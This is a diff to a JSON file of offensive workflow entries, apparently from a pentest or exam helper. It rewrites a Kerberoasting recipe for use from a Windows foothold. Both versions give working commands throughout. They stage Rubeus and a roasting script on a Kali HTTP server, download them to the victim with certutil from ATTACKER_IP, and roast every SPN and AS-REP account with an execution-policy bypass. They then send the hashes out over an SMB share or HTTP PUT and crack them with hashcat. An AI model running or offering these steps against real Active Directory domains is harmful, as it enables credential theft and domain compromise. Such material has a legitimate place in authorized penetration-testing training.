@@ -22749,15 +22749,16 @@
   "kind": "check",
   "workflow": true,
   "title": "Markroast — Kerberoast from a Windows foothold",
-  "description": "Already on a domain-joined Windows box with any valid domain cred? This is the faster route: Kali serves markroast.ps1 + Rubeus.exe with PUT enabled, Windows pulls them in, markroast roasts on-host and PUTs the hashes straight back for cracking. No local admin needed.",
+  "description": "Already on a domain-joined Windows box with any valid domain cred? This is the faster route: serve ~/evil over HTTP, pull markroast.ps1 + Rubeus.exe to the box, roast on-host, then SMB the hash files back to Kali to crack. No local admin needed.",
   "objective": "Roast every SPN account (and optionally AS-REP accounts) through Rubeus/markroast from a Windows foothold, exfil the hashes back to Kali and crack them.",
   "commands": [
    {
-    "cmd": "markserve /home/mark/evil --upload --port 8080",
-    "explanation": "Serve ~/evil over HTTP with PUT uploads enabled. Rubeus.exe and markroast.ps1 are already staged there; -UploadUrl in Step 4 will PUT the hash files straight back here."
+    "cmd": "cd ~/evil && python3 -m http.server 8081",
+    "explanation": "Serve ~/evil over HTTP. markroast.ps1 and Rubeus.exe are already staged there. Leave this running in its own terminal.",
+    "env": "kali"
    },
    {
-    "cmd": "iwr -UseBasicParsing http://<KALI_IP>:8080/markroast.ps1 -OutFile $env:TEMP\\markroast.ps1; iwr -UseBasicParsing http://<KALI_IP>:8080/Rubeus.exe -OutFile $env:TEMP\\Rubeus.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/markroast.ps1 %TEMP%\\markroast.ps1 && certutil -urlcache -f http://ATTACKER_IP:8081/Rubeus.exe %TEMP%\\Rubeus.exe\"",
     "explanation": "On your Windows foothold: pull both files into %TEMP%. markroast auto-discovers Rubeus.exe when it sits in the same folder, so no -RubeusPath flag needed.",
     "env": "windows"
    },
@@ -22767,32 +22768,46 @@
     "env": "windows"
    },
    {
-    "cmd": "powershell -ep bypass -f $env:TEMP\\markroast.ps1 -Auto -Scope all -UploadUrl http://<KALI_IP>:8080/",
-    "explanation": "The real roast: requests every SPN account's TGS, writes markroast_hashes.m13100.txt (RC4) and .m19700.txt (AES256) separately, then PUTs each file back to the markserve upload dir.",
+    "cmd": "powershell -ep bypass -f $env:TEMP\\markroast.ps1 -Auto -Scope all -HashFile $env:TEMP\\markroast_hashes",
+    "explanation": "The real roast: requests every SPN account's TGS and writes markroast_hashes.m13100.txt (RC4) and .m19700.txt (AES256) into %TEMP%, one file per hashcat mode so a cracking run never mixes modes.",
     "env": "windows"
    }
   ],
   "alternatives": [
    {
-    "cmd": "hashcat -m 13100 ~/evil/uploads/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt",
-    "explanation": "Kali: crack the RC4 TGS hashes first - orders of magnitude faster than AES. Plain rockyou gets most exam service accounts."
+    "cmd": "impacket-smbserver s ~/evil -smb2support -username k -password k",
+    "explanation": "Exfil share: start a quick SMB server over ~/evil so the Windows box can copy the hash files straight back to Kali. Leave it running.",
+    "env": "kali"
    },
    {
-    "cmd": "hashcat -m 19700 ~/evil/uploads/markroast_hashes.m19700.txt /usr/share/wordlists/rockyou.txt",
-    "explanation": "Kali: AES256 TGS, if any came back. Slower but the same wordlist still cracks weak service passwords. Use -m 19600 for AES128."
-   },
-   {
-    "cmd": "hashcat -m 13100 ~/evil/uploads/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
-    "explanation": "Rockyou exhausted on RC4? Rerun with best64 for the obvious mutations (Password1!, Summer2024). OneRuleToRuleThemAll is the heavier follow-up - background it and move on."
-   },
-   {
-    "cmd": "powershell -ep bypass -f $env:TEMP\\markroast.ps1 -Auto -Scope asrep -UploadUrl http://<KALI_IP>:8080/",
-    "explanation": "Windows: AS-REP sibling - accounts with DontRequirePreauth, no valid creds needed at all. Writes a .m18200.txt file alongside the TGS files.",
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\markroast_hashes.m13100.txt \\\\ATTACKER_IP\\s\\ && copy %TEMP%\\markroast_hashes.m19700.txt \\\\ATTACKER_IP\\s\\\"",
+    "explanation": "On the box: mount the share and copy both hash files back - they land in ~/evil on Kali. Skip the m19700 copy if the roast produced no AES hashes.",
     "env": "windows"
    },
    {
-    "cmd": "hashcat -m 18200 ~/evil/uploads/markroast_hashes.m18200.txt /usr/share/wordlists/rockyou.txt",
-    "explanation": "Kali: crack the AS-REP hashes. Note 13100 vs 18200 - same `$krb5...$23$` prefix but different hashcat modes; markroast tracks the real mode per account so the files are never mixed."
+    "cmd": "hashcat -m 13100 ~/evil/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Crack the RC4 TGS hashes first - orders of magnitude faster than AES. Plain rockyou gets most exam service accounts.",
+    "env": "kali"
+   },
+   {
+    "cmd": "hashcat -m 19700 ~/evil/markroast_hashes.m19700.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "AES256 TGS, if any came back. Slower but the same wordlist still cracks weak service passwords. Use -m 19600 for AES128.",
+    "env": "kali"
+   },
+   {
+    "cmd": "hashcat -m 13100 ~/evil/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
+    "explanation": "Rockyou exhausted on RC4? Rerun with best64 for the obvious mutations (Password1!, Summer2024). OneRuleToRuleThemAll is the heavier follow-up - background it and move on.",
+    "env": "kali"
+   },
+   {
+    "cmd": "powershell -ep bypass -f $env:TEMP\\markroast.ps1 -Auto -Scope asrep -HashFile $env:TEMP\\markroast_hashes",
+    "explanation": "AS-REP sibling - accounts with DontRequirePreauth, no valid creds needed at all. Writes markroast_hashes.m18200.txt; copy it back the same way and crack with -m 18200.",
+    "env": "windows"
+   },
+   {
+    "cmd": "hashcat -m 18200 ~/evil/markroast_hashes.m18200.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Crack the AS-REP hashes. Note 13100 vs 18200 - same `$krb5...$23$` prefix but different hashcat modes; markroast tracks the real mode per account so the files are never mixed.",
+    "env": "kali"
    },
    {
     "cmd": "",
